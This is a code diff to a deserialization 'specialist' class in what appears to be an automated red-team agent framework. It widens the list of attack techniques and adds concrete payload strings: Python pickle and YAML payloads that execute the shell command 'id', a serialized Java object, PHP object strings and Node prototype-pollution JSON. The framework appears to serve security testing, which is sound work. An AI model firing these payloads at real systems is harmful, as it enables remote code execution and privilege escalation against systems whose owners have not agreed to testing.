@@ -13,6 +13,7 @@ import base64
 from agents.red_team.specialist_base import (
     SpecialistAgent, AttackContext, SpecialistResult, Payload
 )
+from engine.exploit_taxonomy import get_all_payloads
 
 
 class DeserSpecialist(SpecialistAgent):
@@ -21,23 +22,20 @@ class DeserSpecialist(SpecialistAgent):
     ATTACK_CLASS = 'deserialization'
 
     AVAILABLE_ACTIONS = [
-        'php_unserialize',        # O:8:"stdClass":0:{}
-        'phar_wrapper',           # phar:// wrapper to trigger unserialize
-        'java_ysoserial',         # Commons Collections gadget chain
-        'java_custom_gadget',     # custom gadget for target framework
-        'python_pickle',          # pickle.loads() RCE
-        'dotnet_binary_formatter', # .NET BinaryFormatter gadget
-        'probe_deserializer',     # detect which deserializer is in use
-        'polyglot_payload',       # works across multiple deserializers
-        'type_confusion',         # manipulate type hints
-        'property_oriented_chain', # POP chain for target classes
+        'php_unserialize', 'phar_wrapper',
+        'java_ysoserial', 'java_custom_gadget', 'java_spring',
+        'python_pickle', 'python_yaml',
+        'dotnet_binary_formatter',
+        'node_prototype_pollution', 'node_constructor',
+        'probe_deserializer', 'polyglot_payload',
+        'type_confusion', 'property_oriented_chain',
     ]
 
-    SEED_PAYLOADS = [
+    SEED_PAYLOADS = get_all_payloads('deser')[:20] or [
         'O:8:"stdClass":0:{}',
-        'rO0ABXNyABFqYXZhLnV0aWwuSGFzaE1hcA==',  # Java serialized
-        "cos\nsystem\n(S'id'\ntR.",  # Python pickle
-        '{"__proto__":{"admin":true}}',  # Node.js prototype pollution
+        'rO0ABXNyABFqYXZhLnV0aWwuSGFzaE1hcA==',
+        "cos\nsystem\n(S'id'\ntR.",
+        '{"__proto__":{"admin":true}}',
     ]
 
     TECHNIQUE_TO_PAYLOAD = {
@@ -51,6 +49,11 @@ class DeserSpecialist(SpecialistAgent):
         'polyglot_payload': '{"__class__":"os","__init__":{"cmd":"id"}}',
         'type_confusion': 'O:1:"S":1:{s:4:"type";i:1;}',
         'property_oriented_chain': '',
+        # Extended from taxonomy
+        'python_yaml': '!!python/object/apply:os.system ["id"]',
+        'java_spring': '',  # Spring-specific gadget
+        'node_prototype_pollution': '{"__proto__":{"admin":true}}',
+        'node_constructor': '{"constructor":{"prototype":{"admin":true}}}',
     }
 
     def get_specialist_state_key(self, ctx: AttackContext) -> str:
